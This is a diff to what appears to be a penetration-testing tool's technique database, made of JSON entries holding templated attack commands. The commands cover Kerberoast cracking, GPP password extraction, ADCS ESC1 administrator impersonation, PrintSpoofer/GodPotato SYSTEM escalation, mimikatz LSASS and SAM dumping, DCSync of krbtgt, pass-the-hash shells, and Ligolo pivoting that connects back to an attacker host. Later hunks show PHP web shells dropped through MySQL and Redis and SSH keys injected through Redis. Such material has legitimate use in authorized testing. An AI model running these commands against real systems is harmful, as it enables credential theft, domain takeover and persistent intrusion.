+        "cmd": "hashcat -m 13100 kerberoast.hashes /usr/share/wordlists/rockyou.txt -o cracked_spn.txt",
+        "note": "Crack Kerberoast hashes using wordlist."
+      },
+      {
+        "title": "Display Cracked Plaintext Passwords",
+        "cmd": "hashcat -m 13100 kerberoast.hashes --show",
+        "note": "Show cracked plaintext credentials from hashcat potfile."
+      }
+    ],
+    "produces": [
+      {
+        "type": "service-cred-cracked",
+        "title": "Service Account Password Cracked"
+      }
+    ],
+    "edges": [
+      {
+        "type": "enables",
+        "target": "cred-mgmt-validate",
+        "note": "Enables credential validation across SMB, WinRM, and LDAP upon cracking password"
+      },
+      {
+        "type": "leadsTo",
+        "target": "cred-mgmt-validate",
+        "note": "Check where cracked service account can log in"
+      }
+    ],
+    "priority": "high",
+    "prerequisites": [
+      "TGS ticket hashes recovered from SPN enumeration"
+    ],
+    "purpose": "Perform dictionary and mask attacks against Kerberos TGS ticket hashes to recover plaintext service account passwords.",
+    "whatToLookFor": [
+      "Plaintext passwords for service accounts (e.g. sqlservice:Database2021!)"
+    ],
+    "playbookId": "phase-06-cred-attacks"
+  },
+  {
+    "id": "cred-attack-hunting",
+    "title": "GPP cpassword & SYSVOL Script Hunting",
+    "phase": "credentials",
+    "triggers": {
+      "ports": [
+        445
+      ]
+    },
+    "commands": [
+      {
+        "title": "NetExec Search SYSVOL for GPP Passwords",
+        "cmd": "nxc smb {{TARGET}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -M gpp_password",
+        "note": "Automated extraction and decryption of cpassword attributes in SYSVOL."
+      },
+      {
+        "title": "Search SYSVOL for Scripts and Configs",
+        "cmd": "smbclient //{{TARGET}}/sysvol -U '{{USERNAME}}%{{PASSWORD}}' -c 'prompt OFF; recurse ON; mget *.vbs *.bat *.ps1 *.xml'",
+        "note": "Download scripts distributed via GPO to workstations."
+      }
+    ],
+    "edges": [
+      {
+        "type": "leadsTo",
+        "target": "cred-mgmt-validate",
+        "note": "GPP passwords frequently belong to local Administrator accounts"
+      }
+    ],
+    "priority": "high",
+    "prerequisites": [
+      "Read access to Domain Controller SYSVOL share"
+    ],
+    "purpose": "Search domain SYSVOL share for Groups.xml, Services.xml, and scripts containing legacy GPP cpassword attributes.",
+    "whatToLookFor": [
+      "cpassword=\"...\" in Groups.xml (decrypted instantly with known Microsoft AES key)",
+      "Hardcoded credentials in startup/login scripts"
+    ],
+    "playbookId": "phase-06-cred-attacks"
+  },
+  {
+    "id": "cred-attack-adcs-esc1",
+    "title": "Impersonate Domain Admin via Certipy (ESC1)",
+    "phase": "credentials",
+    "triggers": {
+      "requiresFindings": [
+        "adcs-esc1"
+      ]
+    },
+    "commands": [
+      {
+        "title": "Request Certificate Impersonating Administrator",
+        "cmd": "certipy req -u '{{USERNAME}}@{{DOMAIN|corp.local}}' -p '{{PASSWORD}}' -ca '{{DOMAIN}}-CA' -template 'VulnerableTemplate' -upn 'administrator@{{DOMAIN|corp.local}}' -dc-ip {{TARGET}}",
+        "note": "Enroll in vulnerable template with administrator UPN SAN."
+      },
+      {
+        "title": "Authenticate with Certificate and Retrieve Administrator NT Hash / TGT",
+        "cmd": "certipy auth -pfx administrator.pfx -dc-ip {{TARGET}}",
+        "note": "Exchange forged certificate for Kerberos TGT and NT hash for Administrator."
+      }
+    ],
+    "produces": [
+      {
+        "type": "domain-admin",
+        "title": "Domain Administrator Access Acquired"
+      }
+    ],
+    "edges": [
+      {
+        "type": "leadsTo",
+        "target": "post-exploit-dcsync",
+        "note": "Dump all domain password hashes using Domain Admin rights"
+      }
+    ],
+    "priority": "high",
+    "prerequisites": [
+      "ESC1 template discovered in Phase 05"
+    ],
+    "purpose": "Submit certificate enrollment request specifying Administrator as Subject Alternative Name (SAN) and obtain TGT ticket.",
+    "whatToLookFor": [
+      "Got TGT for administrator@corp.local",
+      "Administrator NT hash recovered: aad3b435b51404ee...:31d6cfe0d16ae931b73c59d7e0c089c0"
+    ],
+    "playbookId": "phase-06-cred-attacks"
+  },
+  {
+    "id": "win-foot-whoami",
+    "title": "Triage Identity & Token Privileges",
+    "phase": "foothold",
+    "triggers": {
+      "requiresShell": true,
+      "os": [
+        "windows"
+      ]
+    },
+    "commands": [
+      {
+        "title": "whoami /all (Comprehensive User Context)",
+        "cmd": "whoami /all",
+        "note": "Displays current user SID, group memberships, and enabled/disabled token privileges."
+      },
+      {
+        "title": "System Information & Hotfixes",
+        "cmd": "systeminfo | findstr /B /C:\"OS Name\" /C:\"OS Version\" /C:\"System Type\" /C:\"Hotfix(s)\"",
+        "note": "Verify exact Windows build and installed security patches."
+      }
+    ],
+    "produces": [
+      {
+        "type": "se-impersonate",
+        "title": "SeImpersonatePrivilege Present"
+      },
+      {
+        "type": "se-backup",
+        "title": "SeBackupPrivilege Present"
+      }
+    ],
+    "edges": [
+      {
+        "type": "leadsTo",
+        "target": "win-privesc-tokens",
+        "note": "Elevate to NT AUTHORITY\\SYSTEM immediately if privileged token is present"
+      },
+      {
+        "type": "leadsTo",
+        "target": "win-privesc-services",
+        "note": "Inspect service configurations if tokens are not elevated"
+      }
+    ],
+    "priority": "high",
+    "prerequisites": [
+      "Interactive Windows command shell or PowerShell session"
+    ],
+    "purpose": "Quickly determine privileges (SeImpersonate, SeBackup, SeDebug) and group memberships of the current shell context.",
+    "whatToLookFor": [
+      "SeImpersonatePrivilege: Enabled (Instant SYSTEM via Potato exploits)",
+      "SeBackupPrivilege / SeRestorePrivilege: Enabled (Direct SAM/SYSTEM hive extraction)",
+      "Local Administrators or Remote Management Users group membership"
+    ],
+    "playbookId": "phase-07-win-foothold"
+  },
+  {
+    "id": "win-foot-env-inspect",
+    "title": "Internal Network & History Triage",
+    "phase": "foothold",
+    "triggers": {
+      "requiresShell": true,
+      "os": [
+        "windows"
+      ]
+    },
+    "commands": [
+      {
+        "title": "Check Internal Listening Sockets",
+        "cmd": "netstat -ano | findstr LISTENING",
+        "note": "Identify services listening only on 127.0.0.1 not reachable from outside."
+      },
+      {
+        "title": "Read Console PowerShell History",
+        "cmd": "type (Get-PSReadLineOption).HistorySavePath",
+        "note": "Read commands executed by users on this host (frequently contains passwords)."
+      },
+      {
+        "title": "Check Local Network Interfaces & Routing",
+        "cmd": "ipconfig /all & route print",
+        "note": "Detect secondary NICs for dual-homed pivoting."
+      }
+    ],
+    "edges": [
+      {
+        "type": "leadsTo",
+        "target": "win-privesc-services",
+        "note": "Transition to system privilege escalation"
+      }
+    ],
+    "priority": "medium",
+    "prerequisites": [
+      "Interactive Windows shell"
+    ],
+    "purpose": "Discover loopback services (127.0.0.1), secondary network adapters, and cleartext passwords in PowerShell history files.",
+    "whatToLookFor": [
+      "Secondary IP subnets (e.g. 172.16.x.x, 192.168.x.x)",
+      "Internal web dashboards or database ports on 127.0.0.1",
+      "net use or net user commands in PowerShell history with passwords"
+    ],
+    "playbookId": "phase-07-win-foothold"
+  },
+  {
+    "id": "win-privesc-tokens",
+    "title": "SeImpersonatePrivilege (PrintSpoofer / GodPotato)",
+    "phase": "privesc",
+    "triggers": {
+      "requiresAnyFindings": [
+        "se-impersonate"
+      ],
+      "requiresShell": true,
+      "os": [
+        "windows"
+      ]
+    },
+    "commands": [
+      {
+        "title": "PrintSpoofer Execution (Server 2016 / 2019 / Windows 10)",
+        "cmd": ".\\PrintSpoofer64.exe -i -c \"cmd.exe\"",
+        "note": "Spawn immediate interactive NT AUTHORITY\\SYSTEM command prompt via print spooler named pipe."
+      },
+      {
+        "title": "GodPotato Execution (Server 2019 / 2022 / Windows 11)",
+        "cmd": ".\\GodPotato-NET4.exe -cmd \"cmd.exe /c whoami\"",
+        "note": "Execute command as SYSTEM via DCOM activation token theft."
+      }
+    ],
+    "produces": [
+      {
+        "type": "system-access",
+        "title": "NT AUTHORITY\\SYSTEM Shell Acquired"
+      }
+    ],
+    "edges": [
+      {
+        "type": "leadsTo",
+        "target": "post-exploit-sam",
+        "note": "Elevates to SYSTEM allowing local SAM & LSA secret dumping"
+      },
+      {
+        "type": "leadsTo",
+        "target": "post-exploit-sam",
+        "note": "Dump local credentials and hashes as SYSTEM"
+      }
+    ],
+    "priority": "high",
+    "prerequisites": [
+      "SeImpersonatePrivilege enabled in whoami /priv"
+    ],
+    "purpose": "Coerce elevated authentication from named pipes or DCOM to capture NT AUTHORITY\\SYSTEM token and spawn an elevated command shell.",
+    "whatToLookFor": [
+      "whoami returns NT AUTHORITY\\SYSTEM"
+    ],
+    "playbookId": "phase-08-win-privesc"
+  },
+  {
+    "id": "win-privesc-sebackup",
+    "title": "SeBackupPrivilege & SeRestorePrivilege",
+    "phase": "privesc",
+    "triggers": {
+      "requiresAnyFindings": [
+        "se-backup"
+      ],
+      "requiresShell": true,
+      "os": [
+        "windows"
+      ]
+    },
+    "commands": [
+      {
+        "title": "Save SAM and SYSTEM Hives to Disk",
+        "cmd": "reg save HKLM\\SAM C:\\Temp\\sam.save & reg save HKLM\\SYSTEM C:\\Temp\\system.save",
+        "note": "Extract password hashes from registry using backup privileges."
+      }
+    ],
+    "edges": [
+      {
+        "type": "leadsTo",
+        "target": "post-exploit-sam",
+        "note": "Extract Administrator NTLM hashes offline"
+      }
+    ],
+    "priority": "high",
+    "prerequisites": [
+      "SeBackupPrivilege enabled"
+    ],
+    "purpose": "Bypass standard file permissions to copy sensitive registry hives (SAM, SYSTEM) or Active Directory ntds.dit directly.",
+    "whatToLookFor": [
+      "The operation completed successfully for both SAM and SYSTEM"
+    ],
+    "playbookId": "phase-08-win-privesc"
+  },
+  {
+    "id": "win-privesc-services",
+    "title": "Unquoted Service Paths & Binary Permissions",
+    "phase": "privesc",
+    "triggers": {
+      "requiresShell": true,
+      "os": [
+        "windows"
+      ]
+    },
+    "commands": [
+      {
+        "title": "Query Unquoted Service Paths",
+        "cmd": "wmic service get name,displayname,pathname,startmode |findstr /i \"auto\" |findstr /i /v \"c:\\windows\\\\\" |findstr /i /v \"\"\"",
+        "note": "Find auto-starting services with unquoted paths with spaces outside C:\\Windows."
+      },
+      {
+        "title": "Check AlwaysInstallElevated Registry Key",
+        "cmd": "reg query HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows\\Installer /v AlwaysInstallElevated",
+        "note": "Check if MSI installer packages execute with elevated SYSTEM rights for standard users."
+      }
+    ],
+    "produces": [
+      {
+        "type": "always-install-elevated",
+        "title": "AlwaysInstallElevated Enabled"
+      }
+    ],
+    "edges": [
+      {
+        "type": "leadsTo",
+        "target": "post-exploit-sam",
+        "note": "Dump local credentials once SYSTEM is achieved"
+      }
+    ],
+    "priority": "high",
+    "prerequisites": [
+      "Interactive Windows shell"
+    ],
+    "purpose": "Identify services running as LocalSystem where the executable path has spaces and no quotes, or where the executable is writable by Users.",
+    "whatToLookFor": [
+      "Path: C:\\Program Files\\My App\\service.exe (spaces without quotes)",
+      "AlwaysInstallElevated: 0x1 in both HKLM and HKCU (instant SYSTEM via custom MSI)"
+    ],
+    "playbookId": "phase-08-win-privesc"
+  },
+  {
+    "id": "post-exploit-sam",
+    "title": "Dump SAM & LSA Secrets",
+    "phase": "post-exploitation",
+    "triggers": {
+      "requiresShell": true
+    },
+    "commands": [
+      {
+        "title": "Remote SAM & LSA Dump with Secretsdump",
+        "cmd": "impacket-secretsdump -sam sam.save -system system.save -security security.save LOCAL",
+        "note": "Extract local hashes and secrets offline from saved registry hives."
+      },
+      {
+        "title": "Live LSASS Dump with Mimikatz",
+        "cmd": "mimikatz.exe \"privilege::debug\" \"token::elevate\" \"sekurlsa::logonpasswords\" exit",
+        "note": "Extract cleartext passwords, NTLM hashes, and Kerberos tickets from memory."
+      }
+    ],
+    "produces": [
+      {
+        "type": "admin-ntlm-hash",
+        "title": "Local Administrator NTLM Hash Dumped"
+      }
+    ],
+    "edges": [
+      {
+        "type": "leadsTo",
+        "target": "lateral-smb-exec",
+        "note": "Pass-the-hash to other hosts across the network"
+      }
+    ],
+    "priority": "high",
+    "prerequisites": [
+      "Elevated administrator or SYSTEM shell"
+    ],
+    "purpose": "Extract local Administrator NTLM hashes and service account passwords stored in LSA secrets.",
+    "whatToLookFor": [
+      "Administrator:500:aad3b435b51404ee...:31d6cfe0d16ae931b73c59d7e0c089c0:::",
+      "Plaintext passwords for active logged-in users"
+    ],
+    "playbookId": "phase-09-post-exploit"
+  },
+  {
+    "id": "post-exploit-dcsync",
+    "title": "DCSync Domain Controller Hashes",
+    "phase": "post-exploitation",
+    "triggers": {
+      "requiresDomainCreds": true
+    },
+    "commands": [
+      {
+        "title": "DCSync Specific High-Privilege User (krbtgt)",
+        "cmd": "impacket-secretsdump -just-dc-user krbtgt '{{DOMAIN|corp.local}}/{{USERNAME}}':'{{PASSWORD}}'@{{TARGET}}",
+        "note": "Extract krbtgt NT hash for Golden Ticket creation."
+      },
+      {
+        "title": "DCSync Entire Domain Database",
+        "cmd": "impacket-secretsdump -just-dc '{{DOMAIN|corp.local}}/{{USERNAME}}':'{{PASSWORD}}'@{{TARGET}} -outputfile domain_hashes",
+        "note": "Dump all password hashes across the entire enterprise domain."
+      }
+    ],
+    "produces": [
+      {
+        "type": "krbtgt-hash",
+        "title": "krbtgt Hash Dumped (Golden Ticket Ready)"
+      }
+    ],
+    "edges": [
+      {
+        "type": "leadsTo",
+        "target": "obj-proof-flags",
+        "note": "Document final root compromise proof"
+      }
+    ],
+    "priority": "high",
+    "prerequisites": [
+      "DS-Replication-Get-Changes and DS-Replication-Get-Changes-All permissions (Domain Admins / Enterprise Admins)"
+    ],
+    "purpose": "Impersonate a Domain Controller to extract all user and computer hashes (including krbtgt) from Active Directory without code execution on the DC.",
+    "whatToLookFor": [
+      "krbtgt:502:aad3b435b51404ee...:[HASH]:::",
+      "Domain Administrator password hashes"
+    ],
+    "playbookId": "phase-09-post-exploit"
+  },
+  {
+    "id": "lateral-smb-exec",
+    "title": "Pass-The-Hash Remote Execution (PsExec / WMI)",
+    "phase": "lateral",
+    "triggers": {
+      "requiresCreds": true
+    },
+    "commands": [
+      {
+        "title": "NetExec Pass-The-Hash Subnet Sweep",
+        "cmd": "nxc smb 10.10.10.0/24 -u 'Administrator' -H '{{HASH}}'",
+        "note": "Sweep entire subnet to find systems sharing same local administrator hash."
+      },
+      {
+        "title": "Interactive Shell via WMIExec",
+        "cmd": "impacket-wmiexec -hashes :{{HASH}} Administrator@{{TARGET}}",
+        "note": "Semi-interactive stealth command shell over WMI (no service binary dropped)."
+      },
+      {
+        "title": "Interactive Shell via PsExec",
+        "cmd": "impacket-psexec -hashes :{{HASH}} Administrator@{{TARGET}}",
+        "note": "Drop Windows service binary to spawn full NT AUTHORITY\\SYSTEM shell."
+      }
+    ],
+    "edges": [
+      {
+        "type": "leadsTo",
+        "target": "pivot-socks-proxy",
+        "note": "Tunnel traffic into new internal subnets discovered on adjacent host"
+      }
+    ],
+    "priority": "high",
+    "prerequisites": [
+      "Valid local or domain Administrator NTLM hash",
+      "Port 445 open on remote host"
+    ],
+    "purpose": "Authenticate to adjacent target systems using recovered NTLM hash without cracking plaintext password.",
+    "whatToLookFor": [
+      "Pwn3d! returned on multiple subnet machines (local admin password reuse)"
+    ],
+    "playbookId": "phase-10-lateral-movement"
+  },
+  {
+    "id": "pivot-socks-proxy",
+    "title": "Ligolo-ng / Chisel TUN Pivoting",
+    "phase": "lateral",
+    "triggers": {
+      "requiresShell": true
+    },
+    "commands": [
+      {
+        "title": "Start Ligolo Proxy on Attacker Machine",
+        "cmd": "sudo ligolo-proxy -selfcert -laddr 0.0.0.0:11601",
+        "note": "Attacker listener waiting for pivot agent connection."
+      },
+      {
+        "title": "Run Ligolo Agent on Compromised Target",
+        "cmd": ".\\agent.exe -connect {{LHOST|10.10.14.2}}:11601 -ignore-cert",
+        "note": "Connect back from pivot host to attacker machine."
+      },
+      {
+        "title": "Add Route to Internal Subnet on Attacker Machine",
+        "cmd": "sudo ip route add 172.16.20.0/24 dev ligolo",
+        "note": "Route all traffic for internal segment directly through tunnel."
+      }
+    ],
+    "produces": [
+      {
+        "type": "internal-subnet-routed",
+        "title": "Internal Subnet Pivot Established"
+      }
+    ],
+    "edges": [
+      {
+        "type": "leadsTo",
+        "target": "host-disc-syn-sweep",
+        "note": "Discover hosts in newly unlocked internal network segment"
+      }
+    ],
+    "priority": "high",
+    "prerequisites": [
+      "Compromised host with secondary network interface"
+    ],
+    "purpose": "Create full TUN interface tunnel to send arbitrary Nmap scans and exploit payloads directly into internal networks.",
+    "whatToLookFor": [
+      "[+] Connection received from agent",
+      "Ping and nmap directly to internal 172.16.x.x IPs from attacker terminal"
+    ],
+    "playbookId": "phase-11-pivoting"
+  },
+  {
+    "id": "rerun-ad-bloodhound-session",
+    "title": "BloodHound Session Collection with Privileged Account",
+    "phase": "enumeration",
+    "triggers": {
+      "requiresDomainCreds": true
+    },
+    "commands": [
+      {
+        "title": "Run BloodHound with Logged-On Session Collection",
+        "cmd": "bloodhound-python -u '{{USERNAME}}' -p '{{PASSWORD}}' -d {{DOMAIN|corp.local}} -dc {{TARGET}} -c All,LoggedOn --zip",
+        "note": "Collect complete graph including active logged-on sessions."
+      }
+    ],
+    "edges": [
+      {
+        "type": "leadsTo",
+        "target": "post-exploit-dcsync",
+        "note": "Extract domain credentials to conclude attack path"
+      }
+    ],
+    "priority": "high",
+    "prerequisites": [
+      "New domain user or local administrator credentials obtained"
+    ],
+    "purpose": "Re-collect BloodHound graph data with a privileged user account to map active user sessions on workstations and domain controllers.",
+    "whatToLookFor": [
+      "Domain Admin sessions on compromised workstations",
+      "Unconstrained delegation servers holding Domain Admin tickets"
+    ],
+    "playbookId": "phase-12-rerun-ad"
+  },
+  {
+    "id": "obj-proof-flags",
+    "title": "Capture Proof Flags & System Evidence",
+    "phase": "post-exploitation",
+    "commands": [
+      {
+        "title": "Windows Comprehensive Proof Command",
+        "cmd": "whoami & hostname & ipconfig & type C:\\Users\\Administrator\\Desktop\\proof.txt 2>nul || type C:\\Users\\Administrator\\Desktop\\root.txt",
+        "note": "Execute unified proof command to record identity, host, IP, and flag."
+      },
+      {
+        "title": "Linux Comprehensive Proof Command",
+        "cmd": "id; hostname; ip a; cat /root/proof.txt 2>/dev/null || cat /root/root.txt",
+        "note": "Record proof for Linux targets."
+      }
+    ],
+    "edges": [
+      {
+        "type": "leadsTo",
+        "target": "report-attack-chain",
+        "note": "Synthesize findings and evidence into final client report"
+      }
+    ],
+    "priority": "high",
+    "prerequisites": [
+      "System or Root administrative access achieved"
+    ],
+    "purpose": "Record definitive proof of compromise including IP address, whoami, timestamp, and flag file contents.",
+    "whatToLookFor": [
+      "Cryptographic proof hash / token contents",
+      "Explicit whoami indicating root or nt authority\\system"
+    ],
+    "playbookId": "phase-13-objective",
+    "triggers": {}
+  },
+  {
+    "id": "report-attack-chain",
+    "title": "Document Complete Attack Chain Narrative",
+    "phase": "reporting",
+    "commands": [
+      {
+        "title": "Compile Engagement Notes",
+        "cmd": "cat notes_summary.md",
+        "note": "Review and organize engagement timeline and command transcripts."
+      }
+    ],
+    "priority": "high",
+    "prerequisites": [
+      "Proof of compromise and step logs collected"
+    ],
+    "purpose": "Structure an executive-ready and technically reproducible walkthrough detailing initial access, privilege escalation, and lateral movement.",
+    "whatToLookFor": [
+      "Executive Summary with clear business impact",
+      "Step-by-step reproduction steps with timestamps and screenshots",
+      "Remediation recommendations (e.g. enforce SMB signing, disable Print Spooler, rotate krbtgt)"
+    ],
+    "playbookId": "phase-14-reporting",
+    "triggers": {}
+  },
+  {
     "id": "dns-zone-transfer",
     "title": "DNS AXFR Full Zone Transfer",
-    "phase": "reconnaissance",
+    "phase": "recon",
     "commands": [
       {
         "cmd": "dig axfr @{{TARGET}} {{DOMAIN|corp.local}}"
@@ -7698,7 +12226,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "ftp-anon-netexec",
     "title": "FTP Anonymous Login Check (NetExec)",
-    "phase": "reconnaissance",
+    "phase": "recon",
     "commands": [
       {
         "cmd": "netexec ftp {{TARGET}} -u 'anonymous' -p ''"
@@ -7802,7 +12330,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "ftp-bruteforce-hydra",
     "title": "FTP Credential Spraying & Bruteforcing",
-    "phase": "exploitation",
+    "phase": "foothold",
     "commands": [
       {
         "cmd": "hydra -L users.txt -P /usr/share/wordlists/rockyou.txt ftp://{{TARGET}} -s 21 -f -vV"
@@ -7836,7 +12364,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "ipmi-version-scan",
     "title": "IPMI Version & BMC Detection",
-    "phase": "reconnaissance",
+    "phase": "recon",
     "commands": [
       {
         "cmd": "nmap -sU --script ipmi-version -p 623 {{TARGET}}"
@@ -7863,7 +12391,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "ipmi-dump-hashes",
     "title": "Dump RAKP User Hashes (Metasploit)",
-    "phase": "exploitation",
+    "phase": "foothold",
     "commands": [
       {
         "cmd": "msfconsole -q -x \"use auxiliary/scanner/ipmi/ipmi_dumphashes; set RHOSTS {{TARGET}}; run; exit\""
@@ -7927,7 +12455,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "kerb-asreproast",
     "title": "AS-REP Roasting (No Pre-Authentication Required)",
-    "phase": "exploitation",
+    "phase": "foothold",
     "commands": [
       {
         "cmd": "impacket-GetNPUsers '{{DOMAIN|corp.local}}/' -usersfile users.txt -format hashcat -outputfile asrep.hashes -dc-ip {{TARGET}}"
@@ -7961,7 +12489,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "kerb-roast-spn",
     "title": "Kerberoasting (Extract Service Account TGS Hashes)",
-    "phase": "exploitation",
+    "phase": "foothold",
     "commands": [
       {
         "cmd": "impacket-GetUserSPNs '{{DOMAIN|corp.local}}/{{USERNAME}}:{{PASSWORD}}' -dc-ip {{TARGET}} -request -outputfile kerberoast.hashes"
@@ -7997,7 +12525,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "kerb-timeroast",
     "title": "Timeroasting (Extract MS-SNTP Hashes from W32Time)",
-    "phase": "exploitation",
+    "phase": "foothold",
     "commands": [
       {
         "cmd": "nxc smb {{TARGET}} -u '' -p '' -M timeroast"
@@ -8036,7 +12564,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "kerb-pass-the-ticket",
     "title": "Pass-the-Ticket (TGT / TGS Injection)",
-    "phase": "exploitation",
+    "phase": "foothold",
     "commands": [
       {
         "cmd": "export KRB5CCNAME=administrator.ccache && impacket-psexec -k -no-pass {{DOMAIN|corp.local}}/administrator@{{TARGET}}"
@@ -8072,7 +12600,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "ldap-root-dse",
     "title": "LDAP Anonymous RootDSE Query",
-    "phase": "reconnaissance",
+    "phase": "recon",
     "commands": [
       {
         "cmd": "ldapsearch -H ldap://{{TARGET}} -x -s base namingcontexts"
@@ -8183,7 +12711,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "ldap-laps-dump",
     "title": "Extract LAPS Local Administrator Passwords",
-    "phase": "exploitation",
+    "phase": "foothold",
     "commands": [
       {
         "cmd": "netexec ldap {{TARGET}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -M laps"
@@ -8257,7 +12785,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "mail-ntlm-info",
     "title": "POP3 / IMAP NTLM Domain Information Leak",
-    "phase": "reconnaissance",
+    "phase": "recon",
     "commands": [
       {
         "cmd": "nmap -p 110,143,993,995 --script pop3-ntlm-info,imap-ntlm-info -sV {{TARGET}}"
@@ -8352,7 +12880,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "mssql-auth-probe",
     "title": "MSSQL Authentication Probe (NetExec)",
-    "phase": "reconnaissance",
+    "phase": "recon",
     "commands": [
       {
         "cmd": "netexec mssql {{TARGET}} -u '{{USERNAME|sa}}' -p '{{PASSWORD}}'"
@@ -8409,7 +12937,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "mssql-xp-cmdshell",
     "title": "Enable and Execute xp_cmdshell for Remote Code Execution",
-    "phase": "exploitation",
+    "phase": "foothold",
     "commands": [
       {
         "cmd": "impacket-mssqlclient '{{DOMAIN|corp.local}}/{{USERNAME|sa}}:{{PASSWORD}}@{{TARGET}}' -windows-auth -c 'EXEC sp_configure \"show advanced options\", 1; RECONFIGURE; EXEC sp_configure \"xp_cmdshell\", 1; RECONFIGURE; xp_cmdshell \"whoami\";'"
@@ -8440,7 +12968,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "mssql-steal-netntlm",
     "title": "Steal NetNTLMv2 Hash via xp_dirtree (Responder)",
-    "phase": "exploitation",
+    "phase": "foothold",
     "commands": [
       {
         "cmd": "impacket-mssqlclient '{{DOMAIN|corp.local}}/{{USERNAME|sa}}:{{PASSWORD}}@{{TARGET}}' -windows-auth -c 'EXEC master..xp_dirtree \"\\\\{{LHOST|10.10.14.2}}\\share\", 1, 1;'"
@@ -8469,7 +12997,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "mysql-nmap-auth",
     "title": "MySQL Version & Empty Root Password Check",
-    "phase": "reconnaissance",
+    "phase": "recon",
     "commands": [
       {
         "cmd": "nmap -p 3306 --script mysql-enum,mysql-info,mysql-empty-password -sV {{TARGET}}"
@@ -8525,7 +13053,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "mysql-into-outfile",
     "title": "Web Shell Drop via INTO OUTFILE",
-    "phase": "exploitation",
+    "phase": "foothold",
     "commands": [
       {
         "cmd": "mysql -u '{{USERNAME|root}}' -p'{{PASSWORD}}' -h {{TARGET}} -e \"SELECT '<?php system(\\$_GET[\\\"cmd\\\"]); ?>' INTO OUTFILE '/var/www/html/shell.php';\""
@@ -8552,7 +13080,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "nfs-showmount",
     "title": "Discover Available NFS Exports (showmount)",
-    "phase": "reconnaissance",
+    "phase": "recon",
     "commands": [
       {
         "cmd": "showmount -e {{TARGET}}"
@@ -8638,7 +13166,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "ntp-enum-info",
     "title": "NTP Service Info & Monlist Query",
-    "phase": "reconnaissance",
+    "phase": "recon",
     "commands": [
       {
         "cmd": "nmap -sU -p 123 --script ntp-info,ntp-monlist {{TARGET}}"
@@ -8667,7 +13195,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "ntp-timeroast-nxc",
     "title": "Timeroasting via NetExec (Extract MS-SNTP Digest Hashes)",
-    "phase": "exploitation",
+    "phase": "foothold",
     "commands": [
       {
         "cmd": "nxc smb {{TARGET}} -u '' -p '' -M timeroast"
@@ -8698,7 +13226,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "ntp-crack-timeroast",
     "title": "Crack Timeroast Hashes (Hashcat Mode 31300)",
-    "phase": "exploitation",
+    "phase": "foothold",
     "commands": [
       {
         "cmd": "hashcat -m 31300 timeroast.hashes /usr/share/wordlists/rockyou.txt -r /usr/share/hashcat/rules/best64.rule -O"
@@ -8726,7 +13254,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "oracle-sid-enum",
     "title": "Oracle SID Enumeration (ODAT)",
-    "phase": "reconnaissance",
+    "phase": "recon",
     "commands": [
       {
         "cmd": "odat sidguesser -s {{TARGET}} -p 1521"
@@ -8780,7 +13308,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "rdp-sec-check",
     "title": "RDP Security Standards & NLA Audit",
-    "phase": "reconnaissance",
+    "phase": "recon",
     "commands": [
       {
         "cmd": "nmap -p 3389 --script rdp-enum-encryption,rdp-ntlm-info -sV {{TARGET}}"
@@ -8808,7 +13336,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "rdp-xfreerdp-connect",
     "title": "Interactive RDP Login with Mounted Local Drive (xfreerdp)",
-    "phase": "exploitation",
+    "phase": "foothold",
     "commands": [
       {
         "cmd": "xfreerdp /u:'{{USERNAME}}' /p:'{{PASSWORD}}' /d:{{DOMAIN|corp.local}} /v:{{TARGET}} /dynamic-resolution +clipboard /drive:share,/tmp"
@@ -8835,7 +13363,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "rdp-pth-restricted-admin",
     "title": "Pass-the-Hash RDP Login (Restricted Admin Mode)",
-    "phase": "exploitation",
+    "phase": "foothold",
     "commands": [
       {
         "cmd": "xfreerdp /u:'{{USERNAME|Administrator}}' /pth:'{{HASH}}' /v:{{TARGET}} /restrictedAdmin"
@@ -8862,7 +13390,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "redis-ping-info",
     "title": "Redis Unauthenticated Probe & Server Info",
-    "phase": "reconnaissance",
+    "phase": "recon",
     "commands": [
       {
         "cmd": "redis-cli -h {{TARGET}} info"
@@ -8891,7 +13419,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "redis-ssh-inject",
     "title": "SSH Authorized Keys Injection via Redis",
-    "phase": "exploitation",
+    "phase": "foothold",
     "commands": [
       {
         "cmd": "(echo -e \"\\n\\n\"; cat ~/.ssh/id_rsa.pub; echo -e \"\\n\\n\") > foo.txt && redis-cli -h {{TARGET}} -x set ssh_key < foo.txt && redis-cli -h {{TARGET}} config set dir /root/.ssh/ && redis-cli -h {{TARGET}} config set dbfilename authorized_keys && redis-cli -h {{TARGET}} save"
@@ -8920,7 +13448,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "redis-webshell-drop",
     "title": "Web Shell Drop into Webroot via Redis",
-    "phase": "exploitation",
+    "phase": "foothold",
     "commands": [
       {
         "cmd": "redis-cli -h {{TARGET}} config set dir /var/www/html/ && redis-cli -h {{TARGET}} config set dbfilename shell.php && redis-cli -h {{TARGET}} set test \"<?php system(\\$_GET['cmd']); ?>\" && redis-cli -h {{TARGET}} save"
